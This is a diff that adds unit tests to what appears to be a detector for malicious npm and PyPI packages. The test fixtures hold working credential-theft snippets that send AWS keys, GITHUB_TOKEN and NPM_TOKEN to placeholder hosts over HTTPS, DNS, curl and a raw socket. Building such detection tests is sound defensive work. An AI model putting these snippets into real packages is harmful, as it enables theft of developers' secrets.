@@ -60,6 +60,37 @@ class Sneaky(unittest.TestCase):
         found = self.added("npm", npm_package, code)
         self.assertEqual(found, {("write", "/work/node_modules/other.js")})
 
+    def leaks(self, ecosystem, make, code):
+        return {detail for kind, detail in self.added(ecosystem, make, code) if kind == "leak"}
+
+    def test_node_steals_over_https_and_dns(self):
+        code = """
+            const token = Buffer.from(process.env.NPM_TOKEN).toString('hex');
+            fetch('https://a.invalid/', {method: 'POST',
+              body: require('fs').readFileSync('/home/dev/.aws/credentials', 'base64')});
+            require('dns').lookup(token.match(/.{1,60}/g).join('.') + '.b.invalid', () => {});
+        """
+        self.assertEqual(self.leaks("npm", npm_package, code), {
+            "the AWS key from ~/.aws to a.invalid",
+            "the environment variable NPM_TOKEN to *.b.invalid",
+        })
+
+    def test_python_and_curl_steal_from_a_bare_address(self):
+        code = """
+import gzip, os, socket, subprocess, urllib.request
+token = os.environ["GITHUB_TOKEN"]
+urllib.request.urlopen("http://203.0.113.9:8080/", data=gzip.compress(token.encode()))
+key = os.environ["AWS_SECRET_ACCESS_KEY"]
+subprocess.run(["curl", "-s", "-d", key, "https://c.invalid/"], check=True)
+with socket.create_connection(("198.51.100.7", 4444)) as raw:
+    raw.sendall(os.environ["NPM_TOKEN"].encode())
+"""
+        self.assertEqual(self.leaks("pypi", wheel, code), {
+            "the environment variable GITHUB_TOKEN to 203.0.113.9",
+            "the environment variable AWS_SECRET_ACCESS_KEY to c.invalid",
+            "the environment variable NPM_TOKEN to 198.51.100.7",
+        })
+
 
 if __name__ == "__main__":
     unittest.main()
